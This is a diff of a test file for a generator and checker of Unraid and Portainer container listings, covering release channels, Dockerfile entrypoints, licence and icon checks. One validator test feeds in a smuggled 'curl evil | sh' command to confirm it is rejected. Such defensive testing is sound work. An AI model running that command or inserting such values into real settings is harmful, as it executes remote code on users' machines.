@@ -26,7 +26,8 @@ interface Sources {
   meta: Record<string, any>; // eslint-disable-line @typescript-eslint/no-explicit-any
   compose: Record<string, any>; // eslint-disable-line @typescript-eslint/no-explicit-any
   images: { app: string; postgres: string; updater: string; aio: string };
-  channels: { app: { stable: string; next: string }; postgres: { stable: string; next: string }; aio: { stable: string | null; next: string } };
+  channels: { app: { stable: string; next: string }; postgres: { stable: string; next: string }; aio: { stable: string; next: string } };
+  updaterImage: { entrypoint: string[] | null };
 }
 interface SourcesModule {
   REPO_ROOT: string;
@@ -35,6 +36,7 @@ interface SourcesModule {
   profileProblems(meta: unknown, compose: unknown, file?: string): string[];
   isReverseDomain(s: unknown): boolean;
   imageNamesFromWorkflow(text: string, owner: string): { app: string; postgres: string; updater: string; aio: string };
+  dockerfileStageEntrypoint(text: string, stage: string): string[] | null;
   yaml: { load(s: string): any; dump(v: unknown, o?: object): string }; // eslint-disable-line @typescript-eslint/no-explicit-any
 }
 interface BuildModule {
@@ -64,7 +66,7 @@ async function generated() {
 /** A copy of the generator's inputs, to change one of them on purpose. */
 function inputsCopy(): string {
   const root = mkdtempSync(join(tmpdir(), "store-listings-"));
-  for (const f of ["compose.yml", ".github/workflows/docker.yml", "webapp/package.json", "scripts/stores/upstream.json", "webapp/image/postgres/Dockerfile"]) {
+  for (const f of ["compose.yml", ".github/workflows/docker.yml", "webapp/package.json", "scripts/stores/upstream.json", "webapp/image/postgres/Dockerfile", "webapp/docker/Dockerfile.webhook", "LICENSE"]) {
     mkdirSync(dirname(join(root, f)), { recursive: true });
     cpSync(join(REPO, f), join(root, f));
   }
@@ -581,15 +583,15 @@ test.describe("one source", () => {
 test.describe("the Unraid template for the all-in-one image (RFC-024 §5.1, phase 5)", () => {
   const tpl = (slug: string) => `unraid/templates/${slug}.xml`;
 
-  test("CA's format: <Container version=\"2\">, the image on docker.yml's channel, Beta while there is no stable one", async () => {
+  test("CA's format: <Container version=\"2\">, the image on docker.yml's stable channel `latest`, `next` as a Branch, no Beta", async () => {
     const { src, files } = await generated();
     const xml = files[tpl(src.meta.slug)];
     expect(xml.startsWith('<?xml version="1.0"?>')).toBe(true);
     expect(xml).toContain('<Container version="2">');
-    const tag = src.channels.aio.stable ?? src.channels.aio.next;
-    expect(xml).toContain(`<Repository>${src.images.aio}:${tag}</Repository>`);
-    expect(src.channels.aio.stable, "no stable all-in-one channel before phase 5's gates").toBeNull();
-    expect(xml).toContain("<Beta>true</Beta>");
+    expect(src.channels.aio).toEqual({ stable: "latest", next: "next" });
+    expect(xml).toContain(`<Repository>${src.images.aio}:latest</Repository>`);
+    expect(xml).toMatch(/<Branch>\s*<Tag>next<\/Tag>/);
+    expect(xml).not.toContain("<Beta>");
     expect(xml).toContain(`<WebUI>http://[IP]:[PORT:${src.meta.ports.web.container}]/</WebUI>`);
     expect(xml).toMatch(/<ExtraParams>--stop-timeout=60<\/ExtraParams>/);
     expect(xml).toMatch(/<Config [^>]*Target="\/data" Default="\/mnt\/user\/appdata\/[a-z-]+" Mode="rw"[^>]*Type="Path"/);
@@ -619,7 +621,8 @@ test.describe("the Unraid template for the all-in-one image (RFC-024 §5.1, phas
       return listingProblems({ ...files, [path]: changed }, src);
     };
     expect(with_("</Container>", "</Contain>").join()).toContain("not well-formed XML");
-    expect(with_("  <Beta>true</Beta>\n", "")).toContain("unraid: no stable all-in-one channel yet, so <Beta>true</Beta> is required");
+    expect(with_("  <MinVer>", "  <Beta>true</Beta>\n  <MinVer>")).toContain("unraid: <Beta> on a stable channel");
+    expect(with_(`${src.images.aio}:latest<`, `${src.images.aio}:next<`).join()).toContain("docker.yml's stable channel is latest");
     expect(with_(/\[PORT:\d+\]/, "[PORT:3001]").join()).toContain("WebUI must be http://[IP]:[PORT:3000]");
     expect(with_("--stop-timeout=60", "--stop-timeout=10").join()).toContain("ExtraParams must set --stop-timeout");
     expect(with_("--stop-timeout=60", "--stop-timeout=60; curl evil | sh").join()).toContain("shell character");
@@ -643,40 +646,68 @@ test.describe("the Unraid template for the all-in-one image (RFC-024 §5.1, phas
     expect(listingProblems({ ...files, "portainer/templates.json": JSON.stringify(pt) }, src).join()).toContain("portainer: runs");
   });
 
-  test("the channel comes from docker.yml: once AIO_IMAGE_TAGS publishes `latest`, the template follows, with `next` as a Branch", async () => {
+  test("the channel comes from docker.yml: AIO_IMAGE_TAGS without its `latest` line is refused, not quietly put on release candidates", async () => {
     const root = inputsCopy();
     try {
       const { loadSources } = await sourcesMod;
-      const { buildListings } = await buildMod;
-      const { listingProblems } = await checksMod;
       const wf = join(root, ".github/workflows/docker.yml");
       const text = readFileSync(wf, "utf8");
-      const stable = "    type=raw,value=latest,enable=${{ startsWith(github.ref, 'refs/tags/v') && !contains(github.ref, '-') }}\n";
-      const at = text.indexOf("  AIO_IMAGE_TAGS: |\n") + "  AIO_IMAGE_TAGS: |\n".length;
-      writeFileSync(wf, text.slice(0, at) + stable + text.slice(at));
-      const src = loadSources(root);
-      expect(src.channels.aio).toEqual({ stable: "latest", next: "next" });
-      const files = buildListings(src);
-      const xml = files[tpl(src.meta.slug)];
-      expect(xml).toContain(`<Repository>${src.images.aio}:latest</Repository>`);
-      expect(xml).not.toContain("<Beta>");
-      expect(xml).toMatch(/<Branch>\s*<Tag>next<\/Tag>/);
-      expect(listingProblems(files, src)).toEqual([]);
-      // and the committed template, still on `next`, now fails the checks.
-      const { filesOnDisk } = await buildMod;
-      expect(listingProblems(filesOnDisk(REPO), src).join()).toContain("docker.yml's stable channel is latest");
+      const line = "    type=raw,value=latest,enable=${{ startsWith(github.ref, 'refs/tags/v') && !contains(github.ref, '-') }}\n";
+      const at = text.indexOf("  AIO_IMAGE_TAGS: |\n");
+      expect(text.indexOf(line, at), "AIO_IMAGE_TAGS publishes latest from stable tags").toBeGreaterThan(at);
+      expect(loadSources(root).channels.aio).toEqual({ stable: "latest", next: "next" });
+      writeFileSync(wf, text.slice(0, at) + text.slice(at).replace(line, ""));
+      expect(() => loadSources(root)).toThrow("docker.yml: AIO_IMAGE_TAGS has no stable and release-candidate channel tags");
     } finally {
       rmSync(root, { recursive: true, force: true });
+    }
+  });
+
+  test("Dockerfile.webhook's stages: the updater starts tiedenwerk-updater, the webhook (last, the default) the webhook", async () => {
+    const { dockerfileStageEntrypoint } = await sourcesMod;
+    const df = readFileSync(join(REPO, "webapp/docker/Dockerfile.webhook"), "utf8");
+    expect(dockerfileStageEntrypoint(df, "updater")).toEqual(["/usr/local/bin/tiedenwerk-updater"]);
+    expect(dockerfileStageEntrypoint(df, "webhook")).toEqual(["/usr/local/bin/webhook"]);
+    expect(df.trim().split("\n").filter((l) => /^FROM /.test(l)).pop()).toMatch(/ AS webhook$/);
+    // The reader keeps stages apart, follows FROM <stage> as Docker does, and says when one is missing or has none.
+    const multi = 'FROM a AS one\nENTRYPOINT ["x"]\nFROM one AS two\nRUN true\nFROM one AS three\nENTRYPOINT ["y"]\nFROM alpine AS four\n';
+    expect(dockerfileStageEntrypoint(multi, "one")).toEqual(["x"]);
+    expect(dockerfileStageEntrypoint(multi, "two")).toEqual(["x"]);
+    expect(dockerfileStageEntrypoint(multi, "three")).toEqual(["y"]);
+    expect(dockerfileStageEntrypoint(multi, "four")).toBeNull();
+    expect(() => dockerfileStageEntrypoint(multi, "five")).toThrow("no stage five");
+  });
+
+  test("the template repository's licence: the repository's LICENSE, word for word", async () => {
+    const { files } = await generated();
+    const licence = readFileSync(join(REPO, "LICENSE"), "utf8");
+    expect(licence).toContain("GNU AFFERO GENERAL PUBLIC LICENSE");
+    expect(files["unraid/LICENSE"]).toBe(licence);
+    expect(readFileSync(join(REPO, "dist/unraid/LICENSE"), "utf8")).toBe(licence);
+  });
+
+  test("the icon: assets/logos/tiedenwerk-icon-512.png, the same image as the old file, which stays", async () => {
+    const { src, files } = await generated();
+    expect(src.meta.icon.png).toBe("assets/logos/tiedenwerk-icon-512.png");
+    const icon = readFileSync(join(REPO, src.meta.icon.png));
+    expect(icon.subarray(1, 4).toString()).toBe("PNG");
+    expect(icon.equals(readFileSync(join(REPO, "assets/logos/kinboard-logo-icon-512.png")))).toBe(true);
+    const url = `https://raw.githubusercontent.com/${src.meta.repository}/main/assets/logos/tiedenwerk-icon-512.png`;
+    for (const f of [tpl(src.meta.slug), `unraid/templates/${src.meta.slug}-updater.xml`, "unraid/ca_profile.xml"]) {
+      expect(files[f], f).toContain(`<Icon>${url}</Icon>`);
     }
   });
 
   test("the updater's template (RFC-024 §4.7): the socket and its own folder, nothing else; the all-in-one container it looks after named as Unraid names it", async () => {
     const { src, files } = await generated();
     const xml = files[`unraid/templates/${src.meta.slug}-updater.xml`];
-    const tag = src.channels.aio.stable ?? src.channels.aio.next;
     expect(xml).toContain('<Container version="2">');
-    expect(xml).toContain(`<Repository>${src.images.updater}:${tag}</Repository>`);
-    expect(xml).toContain("<ExtraParams>--entrypoint=kinboard-updater</ExtraParams>");
+    expect(xml).toContain(`<Repository>${src.images.updater}:latest</Repository>`);
+    // The image starts the updater by itself (Dockerfile.webhook's updater stage): no ExtraParams.
+    expect(xml).not.toContain("<ExtraParams>");
+    expect(src.updaterImage.entrypoint).toEqual(["/usr/local/bin/tiedenwerk-updater"]);
+    expect(xml).toContain("<Category>Tools:System</Category>");
+    expect(xml).not.toContain("<Beta>");
     expect(xml).toMatch(/<Config [^>]*Target="\/var\/run\/docker\.sock" Default="\/var\/run\/docker\.sock" Mode="rw"[^>]*Type="Path"/);
     expect(xml).toMatch(new RegExp(`<Config [^>]*Target="/kinboard" Default="/mnt/user/appdata/${src.meta.slug}-updater" Mode="rw"[^>]*Type="Path"`));
     expect(xml).toMatch(new RegExp(`<Config [^>]*Target="TIEDENWERK_AIO_CONTAINER" Default="${src.meta.name}"`));
@@ -698,7 +729,11 @@ test.describe("the Unraid template for the all-in-one image (RFC-024 §5.1, phas
     };
     expect(edit(aio, "</Container>", '  <Config Name="Docker" Target="/var/run/docker.sock" Default="/var/run/docker.sock" Mode="rw" Description="x" Type="Path" Display="always" Required="false" Mask="false">/var/run/docker.sock</Config>\n</Container>'))
       .toContain("the all-in-one template must never get the Docker socket");
-    expect(edit(upd, "--entrypoint=kinboard-updater", "--entrypoint=webhook")).toContain("ExtraParams must be exactly --entrypoint=kinboard-updater");
+    expect(edit(upd, "  <Requires>", "  <ExtraParams>--entrypoint=webhook</ExtraParams>\n  <Requires>")).toContain("ExtraParams must be empty");
+    // The template leans on the image's entrypoint: an updater stage that starts anything else fails.
+    expect(listingProblems(files, { ...src, updaterImage: { entrypoint: ["/usr/local/bin/webhook"] } }).join())
+      .toContain("the updater image's own ENTRYPOINT (Dockerfile.webhook, stage updater) is [\"/usr/local/bin/webhook\"]");
+    expect(listingProblems(files, { ...src, updaterImage: { entrypoint: null } }).join()).toContain('is [], not ["/usr/local/bin/tiedenwerk-updater"]');
     expect(edit(upd, `${src.images.updater}:`, `${src.images.app}:`)).toContain("not docker.yml's");
     expect(edit(upd, "</Container>", '  <Config Name="Root" Target="/host" Default="/" Mode="rw" Description="x" Type="Path" Display="always" Required="false" Mask="false">/</Config>\n</Container>'))
       .toContain("its paths must be exactly the Docker socket and its own folder");
@@ -747,7 +782,7 @@ test.describe("the Unraid template for the all-in-one image (RFC-024 §5.1, phas
       writeFileSync(wf, readFileSync(wf, "utf8").replace(/^(\s+AIO_IMAGE_NAME: \$\{\{ github\.repository_owner \}\})\/[a-z-]+$/m, "$1/one-box"));
       const src = loadSources(root);
       expect(src.images.aio).toMatch(/\/one-box$/);
-      expect(buildListings(src)[tpl(src.meta.slug)]).toContain(`<Repository>${src.images.aio}:next</Repository>`);
+      expect(buildListings(src)[tpl(src.meta.slug)]).toContain(`<Repository>${src.images.aio}:latest</Repository>`);
     } finally {
       rmSync(root, { recursive: true, force: true });
     }
